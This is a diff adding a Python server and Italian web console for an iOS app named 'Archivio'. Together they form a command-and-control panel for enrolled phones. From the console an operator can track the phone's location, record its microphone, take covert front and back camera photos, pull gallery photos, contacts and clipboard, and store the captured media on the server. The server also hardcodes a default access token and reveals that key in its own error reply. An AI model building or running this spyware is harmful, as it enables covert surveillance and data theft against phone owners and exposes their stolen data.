@@ -1,0 +1,328 @@
+#!/usr/bin/env python3
+"""Bridge server per l'app iOS "Archivio": protocollo identico all'agente + console web."""
+import json
+import os
+import threading
+import time
+import urllib.parse
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+PORT = int(os.environ.get("PORT", "8802"))
+TOKEN = os.environ.get("TOKEN", "bree2026")
+MEDIA = "/home/briglia/iosapp/media"
+os.makedirs(MEDIA, exist_ok=True)
+
+lock = threading.Lock()
+devices = {}
+_counter = [0]
+
+
+def dev(sid):
+    with lock:
+        d = devices.get(sid)
+        if d is None:
+            d = {"sid": sid, "last": 0.0, "queue": [], "results": {},
+                 "cond": threading.Condition(lock), "info": "", "loc": "",
+                 "history": [], "photos": [], "media": []}
+            devices[sid] = d
+        return d
+
+
+def push(sid, payload, timeout=40):
+    d = dev(sid)
+    with lock:
+        _counter[0] += 1
+        cid = _counter[0]
+        d["queue"].append({"id": cid, "payload": payload})
+        d["cond"].notify_all()
+    end = time.time() + timeout
+    with lock:
+        while cid not in d["results"]:
+            left = end - time.time()
+            if left <= 0:
+                return None
+            d["cond"].wait(min(left, 2.0))
+        return d["results"].pop(cid)
+
+
+PANEL = r"""<!doctype html><html lang="it"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Console</title><style>
+body{font-family:system-ui,-apple-system,'Segoe UI',sans-serif;margin:0;background:#0f1115;color:#e9e9ec}
+header{padding:10px 14px;background:#171a21;display:flex;gap:10px;align-items:center;flex-wrap:wrap;position:sticky;top:0;z-index:5;border-bottom:1px solid #232733}
+select,input,button{font:inherit;background:#20242e;color:#eef;border:1px solid #2f3542;border-radius:8px;padding:8px 10px}
+button{cursor:pointer;background:#232936}
+button:active{transform:scale(.98)}
+button.primary{background:#2f6feb;border-color:#2f6feb;color:#fff}
+.wrap{padding:12px 14px;max-width:900px}
+.tabs{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:12px}
+.tabs button.on{background:#2f6feb;border-color:#2f6feb;color:#fff}
+.pane{display:none}.pane.on{display:block}
+pre{background:#0a0c10;border:1px solid #222833;border-radius:10px;padding:12px;overflow:auto;max-height:380px;white-space:pre-wrap;font-size:13px}
+img{max-width:100%;border-radius:10px;border:1px solid #242a36;margin-top:8px}
+.gal{display:grid;grid-template-columns:repeat(auto-fill,minmax(150px,1fr));gap:8px;margin-top:10px}
+.gal img{margin:0;aspect-ratio:1;object-fit:cover;cursor:pointer}
+audio{width:100%;margin-top:8px}
+.row{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:10px}
+.pill{background:#1b2029;border:1px solid #262d3a;border-radius:999px;padding:4px 10px;font-size:12px;color:#9fb0c8}
+small{color:#7b8798}
+h3{margin:14px 0 6px;font-size:15px;color:#c7d2e0;font-weight:600}
+</style></head><body>
+<header>
+  <b>Console</b>
+  <select id="dev"><option value="">— nessun dispositivo —</option></select>
+  <button onclick="loadDevs()">Aggiorna</button>
+  <span id="st"><small>in attesa</small></span>
+</header>
+<div class="wrap">
+  <div class="tabs">
+    <button id="tb-pos" class="on" onclick="tab('pos')">Posizione</button>
+    <button id="tb-info" onclick="tab('info')">Telefono</button>
+    <button id="tb-cam" onclick="tab('cam')">Fotocamera</button>
+    <button id="tb-gal" onclick="tab('gal')">Galleria</button>
+    <button id="tb-aud" onclick="tab('aud')">Audio</button>
+    <button id="tb-con" onclick="tab('con')">Contatti</button>
+    <button id="tb-dat" onclick="tab('dat')">Dati</button>
+  </div>
+
+  <div class="pane on" id="p-pos">
+    <div class="row"><button class="primary" onclick="loc()">Aggiorna posizione</button>
+      <button onclick="mic(6)">Ascolta 6s</button><button onclick="snap('back')">Scatta dietro</button>
+      <button onclick="snap('front')">Scatta davanti</button></div>
+    <pre id="posout">—</pre>
+    <div id="maphost"></div>
+  </div>
+
+  <div class="pane" id="p-info"><div class="row"><button class="primary" onclick="info()">Leggi scheda</button></div><pre id="infoout">—</pre></div>
+
+  <div class="pane" id="p-cam">
+    <div class="row"><button class="primary" onclick="snap('back')">Scatta dietro</button><button onclick="snap('front')">Scatta davanti</button></div>
+    <img id="camimg" style="display:none">
+    <div id="camerr"><small>nessuno scatto</small></div>
+  </div>
+
+  <div class="pane" id="p-gal">
+    <div class="row"><button class="primary" onclick="photos()">Elenco foto</button></div>
+    <div id="phlist"><small>premi elenco</small></div>
+    <div class="gal" id="phgal"></div>
+  </div>
+
+  <div class="pane" id="p-aud">
+    <div class="row"><button class="primary" onclick="mic(6)">Registra 6s</button><button onclick="mic(15)">15s</button><button onclick="mic(30)">30s</button></div>
+    <div id="auds"></div>
+  </div>
+
+  <div class="pane" id="p-con"><div class="row"><button class="primary" onclick="contacts()">Rubrica</button></div><pre id="conout">—</pre></div>
+
+  <div class="pane" id="p-dat">
+    <div class="row"><input id="msg" placeholder="messaggio a schermo" style="flex:1">
+      <button onclick="say()">Avvisa</button><button onclick="vib()">Vibra</button><button onclick="clip()">Appunti</button></div>
+    <pre id="datout">—</pre>
+  </div>
+</div>
+<script>
+const T = new URLSearchParams(location.search).get('k')||'';
+let SID='';
+const q=s=>document.querySelector(s);
+const enc=s=>encodeURIComponent(s);
+function tab(n){for(const x of ['pos','info','cam','gal','aud','con','dat']){q('#tb-'+x)?.classList.toggle('on',x===n);q('#p-'+x)?.classList.toggle('on',x===n);}}
+async function loadDevs(){
+  const r=await fetch('/api/devices?k='+T).then(r=>r.json()).catch(()=>({devices:[]}));
+  const s=q('#dev'); const cur=s.value;
+  s.innerHTML=r.devices.map(d=>`<option value="${d.sid}">${d.name} · ${d.ago}s · ${d.batt}</option>`).join('')||'<option value="">— nessun dispositivo —</option>';
+  if(cur) s.value=cur; SID=s.value;
+  q('#st').innerHTML='<small>'+(r.devices.length?r.devices.length+' collegati':'in attesa')+'</small>';
+}
+q('#dev').onchange=e=>{SID=e.target.value};
+async function cmd(payload){
+  if(!SID){alert('nessun dispositivo');return null;}
+  const r=await fetch('/api/cmd?k='+T+'&sid='+enc(SID)+'&c='+enc(payload)).then(r=>r.json()).catch(e=>({ok:false,err:''+e}));
+  return r;
+}
+async function info(){const r=await cmd('info');q('#infoout').textContent=r.text||r.err||'—';}
+async function loc(){
+  const r=await cmd('loc'); q('#posout').textContent=r.text||r.err||'—';
+  const m=(r.text||'').match(/^([-\d.]+),([-\d.]+)/);
+  if(m){q('#maphost').innerHTML=`<img src="https://staticmap.openstreetmap.de/staticmap.php?center=${m[1]},${m[2]}&zoom=16&size=800x500&markers=${m[1]},${m[2]},red-pushpin">`;}
+}
+async function mic(sec){const r=await cmd('mic\t'+sec); if(r.url){const a=document.createElement('audio');a.controls=true;a.src=r.url;const d=document.createElement('div');d.appendChild(a);q('#auds').prepend(d);} else {q('#datout').textContent=r.err||'—';}}
+async function snap(pos){const r=await cmd('cam\t'+pos); if(r.url){q('#camimg').src=r.url;q('#camimg').style.display='block';q('#camerr').innerHTML='<small>'+new Date().toLocaleTimeString()+'</small>';} else {q('#camerr').textContent=r.err||'—';}}
+async function photos(){const r=await cmd('photos');q('#phlist').innerHTML='<pre>'+((r.text||r.err||'—').slice(0,3000))+'</pre>';
+  const lines=(r.text||'').split('\n').filter(Boolean).slice(0,40);q('#phgal').innerHTML=lines.map(l=>{const id=l.split('\t')[0];return `<img src="/api/photo?k=${T}&sid=${enc(SID)}&id=${enc(id)}" title="${l.replace(/"/g,'')}">`;}).join('');}
+async function contacts(){const r=await cmd('contacts');q('#conout').textContent=(r.text||r.err||'—').slice(0,20000);}
+async function say(){const m=q('#msg').value;const r=await cmd('say\t'+m);q('#datout').textContent=r.text||r.err||'—';}
+async function vib(){const r=await cmd('vib');q('#datout').textContent=r.text||r.err||'—';}
+async function clip(){const r=await cmd('clip');q('#datout').textContent=r.text||r.err||'—';}
+loadDevs(); setInterval(loadDevs,5000);
+</script></body></html>
+"""
+
+
+class H(BaseHTTPRequestHandler):
+    protocol_version = "HTTP/1.1"
+
+    def log_message(self, *a):
+        pass
+
+    def _send(self, code, body, ctype="text/plain; charset=utf-8", extra=None):
+        if isinstance(body, str):
+            body = body.encode()
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Access-Control-Allow-Origin", "*")
+        if extra:
+            for k, v in extra.items():
+                self.send_header(k, v)
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_POST(self):
+        u = urllib.parse.urlparse(self.path)
+        qs = urllib.parse.parse_qs(u.query)
+        if u.path == "/a/res":
+            sid = qs.get("sid", [""])[0]
+            cid = int(qs.get("id", ["0"])[0] or 0)
+            ok = qs.get("ok", ["1"])[0] == "1"
+            n = int(self.headers.get("Content-Length", "0") or 0)
+            body = self.rfile.read(n) if n else b""
+            if body[:1].isdigit():
+                head, _, rest = body.partition(b"\n")
+                try:
+                    size = int(head)
+                    if size <= len(rest):
+                        body = rest[:size]
+                except ValueError:
+                    pass
+            d = dev(sid)
+            with lock:
+                d["results"][cid] = {"ok": ok, "body": body}
+                d["cond"].notify_all()
+            return self._send(200, "ok")
+        return self._send(404, "not found")
+
+    def do_GET(self):
+        u = urllib.parse.urlparse(self.path)
+        qs = urllib.parse.parse_qs(u.query)
+        p = u.path
+
+        if p in ("/", "/index.html"):
+            if qs.get("k", [""])[0] != TOKEN:
+                return self._send(403, "chiave mancante: aggiungi ?k=" + TOKEN)
+            return self._send(200, PANEL, "text/html; charset=utf-8")
+
+        if p == "/health":
+            return self._send(200, "ok")
+
+        if p == "/a/poll":
+            sid = qs.get("sid", [""])[0]
+            if not sid:
+                return self._send(400, "no sid")
+            d = dev(sid)
+            with lock:
+                d["last"] = time.time()
+            end = time.time() + min(float(qs.get("wait", ["20"])[0] or 20), 30)
+            lines = []
+            with lock:
+                while time.time() < end:
+                    if d["queue"]:
+                        break
+                    d["cond"].wait(1.0)
+                while d["queue"]:
+                    it = d["queue"].pop(0)
+                    lines.append("%d %s" % (it["id"], it["payload"]))
+            return self._send(200, "\n".join(lines))
+
+        if p == "/a/res":
+            sid = qs.get("sid", [""])[0]
+            cid = int(qs.get("id", ["0"])[0] or 0)
+            ok = qs.get("ok", ["1"])[0] == "1"
+            n = int(self.headers.get("Content-Length", "0") or 0)
+            body = self.rfile.read(n) if n else b""
+            if body[:1].isdigit():
+                head, _, rest = body.partition(b"\n")
+                try:
+                    size = int(head)
+                    if size <= len(rest):
+                        body = rest[:size]
+                except ValueError:
+                    pass
+            d = dev(sid)
+            with lock:
+                d["results"][cid] = {"ok": ok, "body": body}
+                d["cond"].notify_all()
+            return self._send(200, "ok")
+
+        if p == "/api/devices":
+            if qs.get("k", [""])[0] != TOKEN:
+                return self._send(403, "no")
+            out = []
+            now = time.time()
+            with lock:
+                for sid, d in devices.items():
+                    batt = ""
+                    m = [l for l in (d.get("info") or "").split("\n") if l.startswith("Batteria")]
+                    if m:
+                        batt = m[-1].split(":", 1)[-1].strip()
+                    out.append({"sid": sid, "name": sid.split("-")[0][:18],
+                                "ago": int(now - d["last"]), "batt": batt})
+            return self._send(200, json.dumps({"devices": out}), "application/json")
+
+        if p == "/api/cmd":
+            if qs.get("k", [""])[0] != TOKEN:
+                return self._send(403, "no")
+            sid = qs.get("sid", [""])[0]
+            c = qs.get("c", [""])[0]
+            if not sid or not c:
+                return self._send(200, json.dumps({"ok": False, "err": "parametri mancanti"}), "application/json")
+            r = push(sid, c, timeout=45)
+            if r is None:
+                return self._send(200, json.dumps({"ok": False, "err": "nessuna risposta dal telefono"}), "application/json")
+            body = r["body"]
+            head = c.split("\t")[0]
+            if head in ("mic", "cam", "photo") and body:
+                ext = "m4a" if head == "mic" else "jpg"
+                name = "%s_%d.%s" % (head, int(time.time()), ext)
+                path = os.path.join(MEDIA, name)
+                with open(path, "wb") as f:
+                    f.write(body)
+                d = dev(sid)
+                with lock:
+                    d["media"].append(name)
+                return self._send(200, json.dumps({"ok": r["ok"], "url": "/media/" + name}), "application/json")
+            text = body.decode("utf-8", "replace")
+            d = dev(sid)
+            if head == "info":
+                with lock:
+                    d["info"] = text
+            if head == "loc":
+                with lock:
+                    d["loc"] = text
+                    d["history"].append(text)
+            return self._send(200, json.dumps({"ok": r["ok"], "text": text[:40000]}), "application/json")
+
+        if p == "/api/photo":
+            if qs.get("k", [""])[0] != TOKEN:
+                return self._send(403, "no")
+            sid = qs.get("sid", [""])[0]
+            aid = qs.get("id", [""])[0]
+            r = push(sid, "photo\t" + aid, timeout=40)
+            if r is None or not r["body"]:
+                return self._send(404, "no")
+            return self._send(200, r["body"], "image/jpeg")
+
+        if p.startswith("/media/"):
+            name = os.path.basename(p)
+            path = os.path.join(MEDIA, name)
+            if not os.path.exists(path):
+                return self._send(404, "no")
+            ctype = "audio/mp4" if name.endswith(".m4a") else "image/jpeg"
+            with open(path, "rb") as f:
+                return self._send(200, f.read(), ctype)
+
+        return self._send(404, "not found")
+
+
+if __name__ == "__main__":
+    print("console su http://0.0.0.0:%d/?k=%s" % (PORT, TOKEN))
+    ThreadingHTTPServer(("0.0.0.0", PORT), H).serve_forever()
